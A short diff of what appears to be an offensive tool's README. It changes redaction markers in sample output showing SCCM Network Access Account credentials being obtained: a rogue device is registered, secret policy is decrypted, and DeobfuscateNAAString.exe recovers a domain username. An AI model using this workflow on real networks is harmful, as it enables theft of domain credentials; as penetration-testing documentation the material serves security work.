@@ -97,13 +97,13 @@ Get NAA by registering and automatically approving a new device, requesting mach
 [+] Received encoded response from server for policy {096db290-7e52-41cb-839c-b8af87b82abf}
 [+] Successfully decoded and decrypted secret policy
 [+] Deleted "CN=ConfigMgr Client Messaging" certificate from My store for CurrentUser
-[+] Encrypted NAA username: 89130000...<redacted>...6C006F00
-[+] Encrypted NAA password: 89130000...<redacted>...8D3C0000
+[+] Encrypted NAA username: 89130000...<REDACTED>...6C006F00
+[+] Encrypted NAA password: 89130000...<REDACTED>...8D3C0000
 [+] Done! Encrypted NAA hex strings can be decrypted offline using the "DeobfuscateNAAString.exe <string>" command
 
-..\..\..\DeobfuscateNAAString\Release\DeobfuscateNAAString.exe 89130000...<redacted>...06C006F00
+..\..\..\DeobfuscateNAAString\Release\DeobfuscateNAAString.exe 89130000...<REDACTED>...06C006F00
 Plaintext: APERTURE\networkaccess
 
-..\..\..\DeobfuscateNAAString\Release\DeobfuscateNAAString.exe 89130000...<redacted>...8D3C0000
-Plaintext: <redacted>
+..\..\..\DeobfuscateNAAString\Release\DeobfuscateNAAString.exe 89130000...<REDACTED>...8D3C0000
+Plaintext: <REDACTED>
 ```
